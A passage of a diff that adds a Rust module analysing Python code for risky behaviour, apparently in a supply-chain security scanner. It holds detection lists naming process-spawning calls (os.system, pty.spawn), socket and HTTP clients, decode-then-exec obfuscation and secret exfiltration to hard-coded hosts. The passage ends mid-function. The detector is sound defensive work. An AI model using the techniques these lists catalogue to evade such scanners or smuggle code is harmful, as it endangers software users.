@@ -1,0 +1,1314 @@
+//! Python analyzer.
+//!
+//! Parses a file with Ruff's parser and records the same capability facts as the JavaScript
+//! analyzer: network access, process execution, dynamic and obfuscated code, hosts, and data
+//! sent to a host written into the code. Two passes: the first learns which local names are
+//! bound to which modules or functions (`import subprocess as sp`, `from os import system`,
+//! `run = os.system`, `m = __import__('os')`), the second resolves every name and attribute
+//! chain to a dotted path (`sp.Popen` is `subprocess.Popen`) and classifies it.
+//!
+//! Bindings are per file, not per scope: a name bound to a module anywhere in the file resolves
+//! to that module everywhere. That over-approximates, which is the safe direction for a diff:
+//! a behavior only matters when it is new.
+//!
+//! The parser recovers from syntax errors, so a file that doesn't fully parse (Python 2 code,
+//! say) still yields the facts of what did.
+
+use std::collections::{BTreeSet, HashMap, HashSet};
+
+use ruff_python_ast::visitor::{self, Visitor};
+use ruff_python_ast::{
+    Expr, ExprAttribute, ExprCall, ExprName, ExprStringLiteral, ExprSubscript, Keyword, ModModule,
+    PySourceType, Stmt, StmtImportFrom,
+};
+use ruff_python_parser::parse_unchecked_source;
+use ruff_text_size::Ranged;
+
+use crate::js::{JsAnalysis, LineIndex, SCHEMES, extract_hosts, padding_fact};
+use crate::model::{Capability, Fact};
+
+pub const API_DECODED_EXEC: &str = "runs code decoded at runtime";
+pub const API_PYARMOR: &str = "PyArmor-protected code";
+
+/// Whether turncoat analyzes this path as Python.
+pub fn is_python_path(path: &str) -> bool {
+    path.ends_with(".py") || path.ends_with(".pyw")
+}
+
+pub fn analyze(source: &str) -> JsAnalysis {
+    let parsed = parse_unchecked_source(source, PySourceType::Python);
+    let module: &ModModule = parsed.syntax();
+    let lines = LineIndex::new(source);
+
+    let loadtime = load_time_functions(&module.body);
+    let mut binder = Binder {
+        ctx: Ctx::LOAD,
+        loadtime: &loadtime,
+        names: HashMap::new(),
+        imports: BTreeSet::new(),
+        deferred_imports: BTreeSet::new(),
+        loop_literals: HashMap::new(),
+    };
+    binder.visit_body(&module.body);
+    let mut detector = Detector {
+        source,
+        lines: &lines,
+        ctx: Ctx::LOAD,
+        loadtime: &loadtime,
+        names: binder.names,
+        facts: Vec::new(),
+        imports: binder.imports,
+        deferred_imports: binder.deferred_imports,
+        loop_literals: binder.loop_literals,
+        quiet: 0,
+        statement_starts: HashSet::new(),
+        docstrings: HashSet::new(),
+        pyarmor: None,
+    };
+    detector.note_docstring(&module.body);
+    detector.visit_body(&module.body);
+    if let Some(fact) = detector.pyarmor.take() {
+        detector.facts.push(fact);
+    }
+    detector
+        .facts
+        .extend(padding_fact(source, &detector.statement_starts, &lines));
+    JsAnalysis {
+        facts: detector.facts,
+        imports: detector.imports,
+        deferred_imports: detector.deferred_imports,
+        parsed: true,
+    }
+}
+
+// ---------------------------------------------------------------------------------------------
+// What runs while the module loads
+// ---------------------------------------------------------------------------------------------
+
+/// Where the walk is: does the code being visited run while the module loads?
+#[derive(Clone, Copy)]
+struct Ctx {
+    executing: bool,
+    /// At the module's top level (not inside a function or class body).
+    module_level: bool,
+}
+
+impl Ctx {
+    const LOAD: Ctx = Ctx {
+        executing: true,
+        module_level: true,
+    };
+}
+
+/// `if __name__ == "__main__":`: runs when the file is a script, not when it is imported.
+fn is_main_guard(test: &Expr) -> bool {
+    let Expr::Compare(c) = test else {
+        return false;
+    };
+    let is_name = |e: &Expr| matches!(e, Expr::Name(n) if n.id.as_str() == "__name__");
+    let is_main = |e: &Expr| string_value(e).is_some_and(|v| v == "__main__");
+    matches!(c.ops.as_ref(), [ruff_python_ast::CmpOp::Eq])
+        && matches!(c.operands.as_ref(), [a, b] if (is_name(a) && is_main(b)) || (is_main(a) && is_name(b)))
+}
+
+/// A visitor that keeps track of whether the code it visits runs at load time: module-level
+/// statements, class bodies, decorators and default values do; function bodies only for
+/// module-level functions that load-time code uses (`loadtime`); lambdas and the
+/// `__main__` block don't.
+trait LoadAware<'a>: Visitor<'a> {
+    fn ctx(&mut self) -> &mut Ctx;
+    fn runs_at_load(&self, function: &str) -> bool;
+
+    /// Visit `stmt` with the right context. False if the caller should walk it as usual.
+    fn visit_load_aware(&mut self, stmt: &'a Stmt) -> bool {
+        match stmt {
+            Stmt::FunctionDef(f) => {
+                for d in &f.decorator_list {
+                    self.visit_decorator(d);
+                }
+                self.visit_parameters(&f.parameters);
+                if let Some(r) = &f.returns {
+                    self.visit_annotation(r);
+                }
+                let saved = *self.ctx();
+                let runs =
+                    saved.executing && saved.module_level && self.runs_at_load(f.name.as_str());
+                *self.ctx() = Ctx {
+                    executing: runs,
+                    module_level: false,
+                };
+                self.visit_body(&f.body);
+                *self.ctx() = saved;
+                true
+            }
+            Stmt::ClassDef(_) => {
+                let saved = *self.ctx();
+                self.ctx().module_level = false;
+                visitor::walk_stmt(self, stmt);
+                *self.ctx() = saved;
+                true
+            }
+            Stmt::If(i) if is_main_guard(&i.test) => {
+                self.visit_expr(&i.test);
+                let saved = *self.ctx();
+                self.ctx().executing = false;
+                self.visit_body(&i.body);
+                *self.ctx() = saved;
+                for clause in &i.elif_else_clauses {
+                    self.visit_elif_else_clause(clause);
+                }
+                true
+            }
+            _ => false,
+        }
+    }
+
+    /// Visit a lambda's body as code that doesn't run yet. True if `expr` was one.
+    fn visit_lambda_deferred(&mut self, expr: &'a Expr) -> bool {
+        if !matches!(expr, Expr::Lambda(_)) {
+            return false;
+        }
+        let saved = *self.ctx();
+        self.ctx().executing = false;
+        visitor::walk_expr(self, expr);
+        *self.ctx() = saved;
+        true
+    }
+}
+
+/// Module-level functions that run while the module loads: those load-time code refers to
+/// (calls them, registers them, decorates with them), and those they refer to in turn.
+fn load_time_functions(body: &[Stmt]) -> HashSet<String> {
+    struct Scan<'a> {
+        ctx: Ctx,
+        defs: HashMap<&'a str, &'a [Stmt]>,
+        used: HashSet<String>,
+    }
+    impl<'a> Visitor<'a> for Scan<'a> {
+        fn visit_stmt(&mut self, stmt: &'a Stmt) {
+            if let Stmt::FunctionDef(f) = stmt
+                && self.ctx.module_level
+            {
+                self.defs.insert(f.name.as_str(), &f.body);
+            }
+            if !self.visit_load_aware(stmt) {
+                visitor::walk_stmt(self, stmt);
+            }
+        }
+        fn visit_expr(&mut self, expr: &'a Expr) {
+            if self.visit_lambda_deferred(expr) {
+                return;
+            }
+            if let Expr::Name(n) = expr
+                && self.ctx.executing
+            {
+                self.used.insert(n.id.to_string());
+            }
+            visitor::walk_expr(self, expr);
+        }
+    }
+    impl<'a> LoadAware<'a> for Scan<'a> {
+        fn ctx(&mut self) -> &mut Ctx {
+            &mut self.ctx
+        }
+        fn runs_at_load(&self, _: &str) -> bool {
+            false
+        }
+    }
+    let mut scan = Scan {
+        ctx: Ctx::LOAD,
+        defs: HashMap::new(),
+        used: HashSet::new(),
+    };
+    scan.visit_body(body);
+    let mut loadtime: HashSet<String> = HashSet::new();
+    loop {
+        let next: Vec<String> = scan
+            .used
+            .iter()
+            .filter(|n| scan.defs.contains_key(n.as_str()) && !loadtime.contains(*n))
+            .cloned()
+            .collect();
+        if next.is_empty() {
+            return loadtime;
+        }
+        for name in next {
+            let body = scan.defs[name.as_str()];
+            loadtime.insert(name);
+            scan.ctx = Ctx {
+                executing: true,
+                module_level: false,
+            };
+            scan.visit_body(body);
+        }
+    }
+}
+
+/// The lines of a `.pth` file that Python executes at startup: those starting with `import `
+/// or `import\t` (`site.addpackage`). Every other line is a path entry, replaced here by an
+/// empty line so line numbers still match the file.
+pub fn pth_code(text: &str) -> Option<String> {
+    let mut any = false;
+    let code: Vec<&str> = text
+        .lines()
+        .map(|line| {
+            if line.starts_with("import ") || line.starts_with("import\t") {
+                any = true;
+                line
+            } else {
+                ""
+            }
+        })
+        .collect();
+    any.then(|| code.join("\n"))
+}
+
+// ---------------------------------------------------------------------------------------------
+// Classification
+// ---------------------------------------------------------------------------------------------
+
+/// Module aliases that are the same module under another name.
+fn canonical(path: &str) -> String {
+    for (from, to) in [
+        ("posix.", "os."),
+        ("nt.", "os."),
+        ("builtins.", ""),
+        ("__builtin__.", ""),
+        ("__builtins__.", ""),
+        ("sys.modules.", ""),
+        ("urllib2.", "urllib.request."),
+        ("httplib.", "http.client."),
+        ("requests.api.", "requests."),
+        ("requests.sessions.", "requests."),
+    ] {
+        if let Some(rest) = path.strip_prefix(from) {
+            return format!("{to}{rest}");
+        }
+    }
+    path.to_string()
+}
+
+const PROCESS_FNS: &[&str] = &[
+    "subprocess.Popen",
+    "subprocess.run",
+    "subprocess.call",
+    "subprocess.check_call",
+    "subprocess.check_output",
+    "subprocess.getoutput",
+    "subprocess.getstatusoutput",
+    "os.system",
+    "os.popen",
+    "os.startfile",
+    "os.posix_spawn",
+    "os.posix_spawnp",
+    "pty.spawn",
+    "commands.getoutput",
+    "commands.getstatusoutput",
+    "asyncio.create_subprocess_exec",
+    "asyncio.create_subprocess_shell",
+];
+/// `os.execv`, `os.spawnlp` and the rest of both families.
+const PROCESS_PREFIXES: &[&str] = &["os.exec", "os.spawn", "popen2."];
+
+const NET_FNS: &[&str] = &[
+    "urllib.request.urlopen",
+    "urllib.request.urlretrieve",
+    "urllib.request.build_opener",
+    "urllib.urlopen",
+    "urllib.urlretrieve",
+    "http.client.HTTPConnection",
+    "http.client.HTTPSConnection",
+    "socket.socket",
+    "socket.create_connection",
+    "ftplib.FTP",
+    "ftplib.FTP_TLS",
+    "smtplib.SMTP",
+    "smtplib.SMTP_SSL",
+    "telnetlib.Telnet",
+    "xmlrpc.client.ServerProxy",
+    "xmlrpclib.ServerProxy",
+    "aiohttp.ClientSession",
+    "aiohttp.request",
+    "urllib3.PoolManager",
+    "urllib3.ProxyManager",
+    "urllib3.HTTPConnectionPool",
+    "urllib3.HTTPSConnectionPool",
+    "urllib3.request",
+    "pycurl.Curl",
+    "websocket.create_connection",
+    "websocket.WebSocketApp",
+    "websockets.connect",
+];
+/// HTTP clients called as `client.<verb>(url, ...)`.
+const HTTP_CLIENTS: &[&str] = &["requests", "httpx"];
+const HTTP_VERBS: &[&str] = &[
+    "get",
+    "post",
+    "put",
+    "patch",
+    "delete",
+    "head",
+    "options",
+    "request",
+    "stream",
+    "Session",
+    "session",
+    "Client",
+    "AsyncClient",
+];
+
+const DYNAMIC_FNS: &[&str] = &[
+    "marshal.loads",
+    "types.CodeType",
+    "types.FunctionType",
+    "runpy.run_path",
+    "runpy.run_module",
+];
+const EXEC_BUILTINS: &[&str] = &["exec", "eval", "compile", "execfile"];
+
+/// Calls that decode or decompress data: inside `exec(...)`, the code being run was hidden.
+const DECODERS: &[&str] = &[
+    "base64.b64decode",
+    "base64.b32decode",
+    "base64.b16decode",
+    "base64.b85decode",
+    "base64.a85decode",
+    "base64.urlsafe_b64decode",
+    "base64.decodebytes",
+    "base64.decodestring",
+    "binascii.unhexlify",
+    "binascii.a2b_base64",
+    "binascii.a2b_hex",
+    "zlib.decompress",
+    "bz2.decompress",
+    "lzma.decompress",
+    "gzip.decompress",
+    "codecs.decode",
+    "marshal.loads",
+    "bytes.fromhex",
+];
+
+fn classify(path: &str) -> Option<Capability> {
+    let path = canonical(path);
+    let p = path.as_str();
+    if PROCESS_FNS.contains(&p) || PROCESS_PREFIXES.iter().any(|x| p.starts_with(x)) {
+        return Some(Capability::ExecProcess);
+    }
+    if NET_FNS.contains(&p) {
+        return Some(Capability::NetOutbound);
+    }
+    if let Some((client, verb)) = p.split_once('.')
+        && HTTP_CLIENTS.contains(&client)
+        && HTTP_VERBS.contains(&verb)
+    {
+        return Some(Capability::NetOutbound);
+    }
+    if DYNAMIC_FNS.contains(&p) || EXEC_BUILTINS.contains(&p) {
+        return Some(Capability::CodeDynamic);
+    }
+    None
+}
+
+// ---------------------------------------------------------------------------------------------
+// Pass 1: bindings
+// ---------------------------------------------------------------------------------------------
+
+struct Binder<'l> {
+    ctx: Ctx,
+    loadtime: &'l HashSet<String>,
+    /// Local name -> dotted paths it may hold.
+    names: HashMap<String, BTreeSet<String>>,
+    /// Modules this file imports while it loads: absolute (`a.b`) or relative (`..a.b`, `.`).
+    imports: BTreeSet<String>,
+    /// Modules imported only inside functions that don't run at load time.
+    deferred_imports: BTreeSet<String>,
+    /// `for name in ('a', 'b')`: the literal strings a loop variable takes.
+    loop_literals: HashMap<String, Vec<String>>,
+}
+
+impl Binder<'_> {
+    fn import(&mut self, module: String) {
+        if self.ctx.executing {
+            self.imports.insert(module);
+        } else {
+            self.deferred_imports.insert(module);
+        }
+    }
+
+    fn bind(&mut self, name: &str, path: String) {
+        self.names.entry(name.to_string()).or_default().insert(path);
+    }
+
+    fn import_from(&mut self, it: &StmtImportFrom) {
+        let dots = ".".repeat(it.level as usize);
+        let module = it.module.as_ref().map(|m| m.as_str()).unwrap_or("");
+        let base = format!("{dots}{module}");
+        if !base.is_empty() {
+            self.import(base.clone());
+        }
+        for alias in &it.names {
+            let name = alias.name.as_str();
+            if name == "*" {
+                continue;
+            }
+            let full = if module.is_empty() {
+                format!("{dots}{name}")
+            } else {
+                format!("{base}.{name}")
+            };
+            // `name` may be a submodule; the resolver drops it if it isn't one.
+            self.import(full.clone());
+            if it.level == 0 {
+                let local = alias.asname.as_ref().map_or(name, |a| a.as_str());
+                self.bind(local, full);
+            }
+        }
+    }
+}
+
+impl<'a> LoadAware<'a> for Binder<'_> {
+    fn ctx(&mut self) -> &mut Ctx {
+        &mut self.ctx
+    }
+    fn runs_at_load(&self, function: &str) -> bool {
+        self.loadtime.contains(function)
+    }
+}
+
+impl<'a> Visitor<'a> for Binder<'_> {
+    fn visit_stmt(&mut self, stmt: &'a Stmt) {
+        match stmt {
+            Stmt::Import(it) => {
+                for alias in &it.names {
+                    let full = alias.name.as_str();
+                    self.import(full.to_string());
+                    match &alias.asname {
+                        Some(local) => self.bind(local.as_str(), full.to_string()),
+                        None => {
+                            let top = full.split('.').next().unwrap_or(full);
+                            self.bind(top, top.to_string());
+                        }
+                    }
+                }
+            }
+            Stmt::ImportFrom(it) => self.import_from(it),
+            Stmt::For(it) => {
+                if let Expr::Name(target) = it.target.as_ref()
+                    && let Some(values) = literal_strings(&it.iter)
+                {
+                    self.loop_literals
+                        .entry(target.id.to_string())
+                        .or_default()
+                        .extend(values);
+                }
+            }
+            // `run = os.system`, `m = __import__('os')`: the name now holds what the value does.
+            Stmt::Assign(it) => {
+                if let [Expr::Name(target)] = it.targets.as_slice() {
+                    for path in static_path(&it.value, &self.names) {
+                        self.bind(target.id.as_str(), path);
+                    }
+                }
+            }
+            _ => {}
+        }
+        if !self.visit_load_aware(stmt) {
+            visitor::walk_stmt(self, stmt);
+        }
+    }
+
+    fn visit_expr(&mut self, expr: &'a Expr) {
+        if self.visit_lambda_deferred(expr) {
+            return;
+        }
+        // `importlib.import_module('x')` and `__import__('x')` load modules like `import x`.
+        if let Expr::Call(call) = expr
+            && let Some(module) = import_call(call, &self.names)
+        {
+            self.import(module);
+        }
+        visitor::walk_expr(self, expr);
+    }
+}
+
+/// `('a', 'b')`, `['a', 'b']`: the strings, if every element is a string literal.
+fn literal_strings(expr: &Expr) -> Option<Vec<String>> {
+    let elts = match expr {
+        Expr::Tuple(t) => &t.elts,
+        Expr::List(l) => &l.elts,
+        Expr::Set(s) => &s.elts,
+        _ => return None,
+    };
+    elts.iter().map(string_value).collect()
+}
+
+/// A dynamic import whose module name is fixed in front (`f"{__name__}.{x}"`, `"pkg." + x`,
+/// `"pkg.%s" % x`), or relative to a package given as the second argument: it loads a module
+/// of a known package, not one the data picks.
+fn anchored_import(call: &ExprCall, source: &str) -> bool {
+    if call.arguments.args.len() > 1
+        || call
+            .arguments
+            .keywords
+            .iter()
+            .any(|k| k.arg.as_ref().is_some_and(|a| a.as_str() == "package"))
+    {
+        return true;
+    }
+    fn anchored(expr: &Expr, source: &str) -> bool {
+        match expr {
+            Expr::StringLiteral(_) => true,
+            Expr::Name(n) => matches!(n.id.as_str(), "__name__" | "__package__"),
+            Expr::Attribute(a) => {
+                a.attr.as_str() == "parent" || matches!(a.attr.as_str(), "__name__" | "__package__")
+            }
+            Expr::FString(f) => {
+                let text = &source[f.range().start().to_usize()..f.range().end().to_usize()];
+                let body = text.find(['"', '\'']).map_or(text, |i| &text[i + 1..]);
+                !body.starts_with('{')
+                    || body.starts_with("{__name__}")
+                    || body.starts_with("{__package__}")
+            }
+            Expr::BinOp(b) => anchored(&b.left, source),
+            // `"pkg.{}".format(x)`
+            Expr::Call(c) => match c.func.as_ref() {
+                Expr::Attribute(a) => a.attr.as_str() == "format" && anchored(&a.value, source),
+                _ => false,
+            },
+            _ => false,
+        }
+    }
+    call.arguments
+        .args
+        .first()
+        .is_some_and(|a| anchored(a, source))
+}
+
+/// `__import__('a.b')` or `importlib.import_module('a.b')` with a literal: the module name.
+fn import_call(call: &ExprCall, names: &HashMap<String, BTreeSet<String>>) -> Option<String> {
+    let literal = call.arguments.args.first().and_then(string_value)?;
+    match call.func.as_ref() {
+        Expr::Name(n) if n.id.as_str() == "__import__" && !names.contains_key("__import__") => {
+            Some(literal)
+        }
+        func if static_path(func, names)
+            .iter()
+            .any(|p| p == "importlib.import_module") =>
+        {
+            Some(literal)
+        }
+        _ => None,
+    }
+}
+
+/// The dotted paths an expression may name: `sp.Popen` with `sp` bound to `subprocess` is
+/// `subprocess.Popen`. Unbound names are themselves (`exec`). Empty if it names nothing
+/// statically.
+fn static_path(expr: &Expr, names: &HashMap<String, BTreeSet<String>>) -> Vec<String> {
+    match expr {
+        Expr::Name(ExprName { id, .. }) => match names.get(id.as_str()) {
+            Some(paths) => paths.iter().cloned().collect(),
+            None => vec![id.to_string()],
+        },
+        Expr::Attribute(ExprAttribute { value, attr, .. }) => static_path(value, names)
+            .into_iter()
+            .map(|p| format!("{p}.{}", attr.as_str()))
+            .collect(),
+        // `sys.modules['os']`, `__builtins__['exec']`
+        Expr::Subscript(ExprSubscript { value, slice, .. }) => match string_value(slice) {
+            Some(key) => static_path(value, names)
+                .into_iter()
+                .map(|p| format!("{p}.{key}"))
+                .collect(),
+            None => Vec::new(),
+        },
+        Expr::Call(call) => {
+            // `__import__('os')` is the module; `__import__('a.b')` returns `a`.
+            if let Expr::Name(n) = call.func.as_ref()
+                && n.id.as_str() == "__import__"
+                && !names.contains_key("__import__")
+            {
+                return call
+                    .arguments
+                    .args
+                    .first()
+                    .and_then(string_value)
+                    .map(|m| vec![m.split('.').next().unwrap_or(&m).to_string()])
+                    .unwrap_or_default();
+            }
+            let funcs = static_path(&call.func, names);
+            if funcs.iter().any(|f| f == "importlib.import_module") {
+                return call
+                    .arguments
+                    .args
+                    .first()
+                    .and_then(string_value)
+                    .into_iter()
+                    .collect();
+            }
+            // `getattr(os, 'system')`
+            if funcs.iter().any(|f| f == "getattr")
+                && let [obj, attr, ..] = call.arguments.args.as_ref()
+            {
+                let attr = string_value(attr).unwrap_or_else(|| "<computed>".into());
+                return static_path(obj, names)
+                    .into_iter()
+                    .map(|p| format!("{p}.{attr}"))
+                    .collect();
+            }
+            Vec::new()
+        }
+        _ => Vec::new(),
+    }
+}
+
+fn string_value(expr: &Expr) -> Option<String> {
+    match expr {
+        Expr::StringLiteral(ExprStringLiteral { value, .. }) => Some(value.to_str().to_string()),
+        _ => None,
+    }
+}
+
+// ---------------------------------------------------------------------------------------------
+// Pass 2: facts
+// ---------------------------------------------------------------------------------------------
+
+struct Detector<'s> {
+    source: &'s str,
+    lines: &'s LineIndex,
+    ctx: Ctx,
+    loadtime: &'s HashSet<String>,
+    names: HashMap<String, BTreeSet<String>>,
+    facts: Vec<Fact>,
+    imports: BTreeSet<String>,
+    deferred_imports: BTreeSet<String>,
+    loop_literals: HashMap<String, Vec<String>>,
+    /// Inside a message (`raise`, `warnings.warn`, logging, `print`): URLs there are for
+    /// people to read, not hosts the code contacts.
+    quiet: u32,
+    statement_starts: HashSet<u32>,
+    /// Start offsets of docstrings, whose URLs are documentation, not hosts the code uses.
+    docstrings: HashSet<u32>,
+    pyarmor: Option<Fact>,
+}
+
+impl Detector<'_> {
+    /// A behavior at `offset`. Importing a function runs nothing, so a binding site counts as
+    /// deferred; its uses say when it runs.
+    fn push(&mut self, capability: Capability, api: String, offset: u32, binding_site: bool) {
+        let (line, column) = self.lines.position(offset);
+        let snippet = self.lines.line_text(self.source, line);
+        self.facts.push(Fact {
+            capability,
+            api,
+            line,
+            column,
+            snippet,
+            binding_site,
+            deferred: binding_site || !self.ctx.executing,
+        });
+    }
+
+    fn note_docstring(&mut self, body: &[Stmt]) {
+        if let Some(Stmt::Expr(e)) = body.first()
+            && matches!(e.value.as_ref(), Expr::StringLiteral(_))
+        {
+            self.docstrings.insert(e.value.range().start().to_u32());
+        }
+    }
+
+    /// A name or attribute chain that resolves to a risky function: `subprocess.Popen`,
+    /// `os.system`, or a local alias of one.
+    fn reference(&mut self, expr: &Expr) {
+        let mut seen = BTreeSet::new();
+        for path in static_path(expr, &self.names) {
+            let path = canonical(&path);
+            // A bare builtin name counts only when called (see `visit_call`).
+            if EXEC_BUILTINS.contains(&path.as_str()) && matches!(expr, Expr::Name(_)) {
+                continue;
+            }
+            if let Some(cap) = classify(&path)
+                && seen.insert(path.clone())
+            {
+                self.push(cap, path, expr.range().start().to_u32(), false);
+            }
+        }
+    }
+
+    fn call(&mut self, call: &ExprCall) {
+        let start = call.range().start().to_u32();
+        let funcs: Vec<String> = static_path(&call.func, &self.names)
+            .iter()
+            .map(|p| canonical(p))
+            .collect();
+        let first = call.arguments.args.first();
+        // `getattr(os, 'system')(...)`, `importlib.import_module('os').system` are not plain
+        // names or attribute chains, so `reference` never sees them.
+        if !matches!(call.func.as_ref(), Expr::Name(_) | Expr::Attribute(_)) {
+            for func in &funcs {
+                if let Some(cap) = classify(func) {
+                    self.push(cap, func.clone(), start, false);
+                }
+            }
+        }
+        for func in &funcs {
+            match func.as_str() {
+                // Running a fixed string (`eval('__IPYTHON__')`) runs code that is right there.
+                "exec" | "eval" | "compile" | "execfile"
+                    if first.is_some_and(|a| string_value(a).is_some()) => {}
+                "exec" | "eval" | "compile" | "execfile" => {
+                    self.push(Capability::CodeDynamic, func.clone(), start, false);
+                    if first.is_some_and(|a| self.decodes(a)) {
+                        self.push(
+                            Capability::CodeObfuscated,
+                            API_DECODED_EXEC.into(),
+                            start,
+                            false,
+                        );
+                    }
+                }
+                "__import__" | "importlib.import_module"
+                    if first.is_some_and(|a| string_value(a).is_none()) =>
+                {
+                    if let Some(Expr::Name(n)) = first
+                        && let Some(values) = self.loop_literals.get(n.id.as_str()).cloned()
+                    {
+                        if self.ctx.executing {
+                            self.imports.extend(values);
+                        } else {
+                            self.deferred_imports.extend(values);
+                        }
+                        continue;
+                    }
+                    if anchored_import(call, self.source) {
+                        continue;
+                    }
+                    self.push(
+                        Capability::CodeDynamic,
+                        format!("{func}(<non-literal>)"),
+                        start,
+                        false,
+                    );
+                }
+                f if f.contains("pyarmor") => self.armored(start),
+                _ => {}
+            }
+        }
+        if let Some(host) = self.data_sent_to_literal_host(call, &funcs) {
+            self.push(Capability::NetSend, host, start, false);
+        }
+    }
+
+    fn armored(&mut self, offset: u32) {
+        if self.pyarmor.is_none() {
+            let (line, column) = self.lines.position(offset);
+            self.pyarmor = Some(Fact {
+                capability: Capability::CodeObfuscated,
+                api: API_PYARMOR.into(),
+                line,
+                column,
+                snippet: self.lines.line_text(self.source, line),
+                binding_site: false,
+                deferred: false,
+            });
+        }
+    }
+
+    /// Does this expression decode data on the way (`base64.b64decode(...)`, `zlib.decompress`,
+    /// `''.join(chr(c) for c in ...)`)?
+    fn decodes(&self, expr: &Expr) -> bool {
+        struct Find<'n> {
+            names: &'n HashMap<String, BTreeSet<String>>,
+            found: bool,
+        }
+        impl<'a> Visitor<'a> for Find<'_> {
+            fn visit_expr(&mut self, expr: &'a Expr) {
+                if let Expr::Call(c) = expr {
+                    let paths = static_path(&c.func, self.names);
+                    if paths.iter().any(|p| {
+                        let p = canonical(p);
+                        DECODERS.contains(&p.as_str()) || p == "chr" || p.ends_with(".decode")
+                    }) {
+                        self.found = true;
+                    }
+                    if let Expr::Attribute(a) = c.func.as_ref()
+                        && matches!(a.attr.as_str(), "decode" | "decompress" | "fromhex")
+                    {
+                        self.found = true;
+                    }
+                }
+                visitor::walk_expr(self, expr);
+            }
+        }
+        let mut f = Find {
+            names: &self.names,
+            found: false,
+        };
+        f.visit_expr(expr);
+        f.found
+    }
+
+    /// `requests.post('https://host/x', data=secrets)`: a request to a host written into the
+    /// code that carries program data, as an argument or inside an f-string URL.
+    fn data_sent_to_literal_host(&self, call: &ExprCall, funcs: &[String]) -> Option<String> {
+        if !funcs
+            .iter()
+            .any(|f| classify(f) == Some(Capability::NetOutbound))
+        {
+            return None;
+        }
+        let url_kw = call
+            .arguments
+            .keywords
+            .iter()
+            .find(|k| k.arg.as_ref().is_some_and(|a| a.as_str() == "url"));
+        let url_expr = call.arguments.args.first().or(url_kw.map(|k| &k.value))?;
+        let (url, url_has_data) = match url_expr {
+            Expr::StringLiteral(s) => (s.value.to_str().to_string(), false),
+            Expr::FString(f) => {
+                let text = &self.source[f.range().start().to_usize()..f.range().end().to_usize()];
+                let interpolated = text.contains('{') && !text.contains("{{");
+                let start = text.find(['"', '\'']).map_or(0, |i| i + 1);
+                (text[start..].to_string(), interpolated)
+            }
+            _ => return None,
+        };
+        let lower = url.trim_start().to_ascii_lowercase();
+        if !SCHEMES.iter().any(|s| lower.starts_with(s)) {
+            return None;
+        }
+        let host = extract_hosts(&lower).into_iter().next()?;
+        let sends = url_has_data
+            || call.arguments.args.iter().skip(1).any(carries_data)
+            || call.arguments.keywords.iter().any(data_keyword);
+        sends.then_some(host)
+    }
+
+    fn hosts(&mut self, text: &str, offset: u32) {
+        if self.quiet > 0 {
+            return;
+        }
+        for host in extract_hosts(text) {
+            self.push(Capability::NetHost, host, offset, false);
+        }
+    }
+}
+
+/// Keyword arguments that carry a request's payload, when not a literal.
+fn data_keyword(k: &Keyword) -> bool {
+    k.arg.as_ref().is_some_and(|a| {
+        matches!(
+            a.as_str(),
+            "data" | "json" | "files" | "params" | "headers" | "body" | "content" | "cookies"
+        )
+    }) && carries_data(&k.value)
+        || k.arg.is_none()
+}
+
+/// Does this argument carry values from the program? Literals and lambdas don't; containers do
+/// if anything inside does.
+fn carries_data(expr: &Expr) -> bool {
+    match expr {
+        Expr::StringLiteral(_)
+        | Expr::BytesLiteral(_)
+        | Expr::NumberLiteral(_)
+        | Expr::BooleanLiteral(_)
+        | Expr::NoneLiteral(_)
+        | Expr::EllipsisLiteral(_)
+        | Expr::Lambda(_) => false,
+        Expr::Dict(d) => d.iter().any(|item| {
+            item.key.is_none()
+                || item.key.as_ref().is_some_and(carries_data)
+                || carries_data(&item.value)
+        }),
+        Expr::List(l) => l.elts.iter().any(carries_data),
+        Expr::Tuple(t) => t.elts.iter().any(carries_data),
+        Expr::Set(s) => s.elts.iter().any(carries_data),
+        _ => true,
+    }
+}
+
+impl<'a> Visitor<'a> for Detector<'_> {
+    fn visit_stmt(&mut self, stmt: &'a Stmt) {
+        self.statement_starts.insert(stmt.range().start().to_u32());
+        match stmt {
+            Stmt::FunctionDef(f) => self.note_docstring(&f.body),
+            Stmt::ClassDef(c) => self.note_docstring(&c.body),
+            // `from os import system`: record where the risky function is imported, so a
+            // renamed or indirect use still counts.
+            Stmt::ImportFrom(it) if it.level == 0 => {
+                let module = it.module.as_ref().map(|m| m.as_str()).unwrap_or("");
+                for alias in &it.names {
+                    let path = canonical(&format!("{module}.{}", alias.name.as_str()));
+                    if let Some(cap) = classify(&path) {
+                        self.push(cap, path, alias.range().start().to_u32(), true);
+                    }
+                    if module.contains("pyarmor") || alias.name.as_str().contains("pyarmor") {
+                        self.armored(alias.range().start().to_u32());
+                    }
+                }
+            }
+            Stmt::Import(it) => {
+                for alias in &it.names {
+                    if alias.name.as_str().contains("pyarmor_runtime") {
+                        self.armored(alias.range().start().to_u32());
+                    }
+                }
+            }
+            Stmt::Raise(_) | Stmt::Assert(_) => {
+                self.quiet += 1;
+                visitor::walk_stmt(self, stmt);
+                self.quiet -= 1;
+                return;
+            }
+            // `__copyright__ = '... (https://example.org)'`: package metadata, not a host the
+            // code talks to.
+            Stmt::Assign(it)
+                if it.targets.iter().all(|t| {
+                    matches!(t, Expr::Name(n) if n.id.starts_with("__") && n.id.ends_with("__"))
+                }) =>
+            {
+                self.quiet += 1;
+                visitor::walk_stmt(self, stmt);
+                self.quiet -= 1;
+                return;
+            }
+            _ => {}
+        }
+        if !self.visit_load_aware(stmt) {
+            visitor::walk_stmt(self, stmt);
+        }
+    }
+
+    fn visit_expr(&mut self, expr: &'a Expr) {
+        if self.visit_lambda_deferred(expr) {
+            return;
+        }
+        match expr {
+            Expr::Name(n) if n.ctx.is_load() => self.reference(expr),
+            Expr::Attribute(a) if a.ctx.is_load() => {
+                self.reference(expr);
+                // Only the outermost chain counts: `urllib.request.urlopen` is one reference.
+                if let Expr::Attribute(_) | Expr::Name(_) = a.value.as_ref() {
+                    self.visit_inner_of_chain(&a.value);
+                    return;
+                }
+            }
+            Expr::Call(call) => {
+                self.call(call);
+                if is_message_call(call) {
+                    self.quiet += 1;
+                    visitor::walk_expr(self, expr);
+                    self.quiet -= 1;
+                    return;
+                }
+                // `setup(url=..., project_urls={...})`: where the project lives, as metadata.
+                if is_setup_call(call) && call.arguments.keywords.iter().any(is_metadata_keyword) {
+                    self.visit_expr(&call.func);
+                    for arg in &call.arguments.args {
+                        self.visit_expr(arg);
+                    }
+                    for kw in &call.arguments.keywords {
+                        let quiet = u32::from(is_metadata_keyword(kw));
+                        self.quiet += quiet;
+                        self.visit_expr(&kw.value);
+                        self.quiet -= quiet;
+                    }
+                    return;
+                }
+            }
+            Expr::StringLiteral(s) => {
+                let start = s.range().start().to_u32();
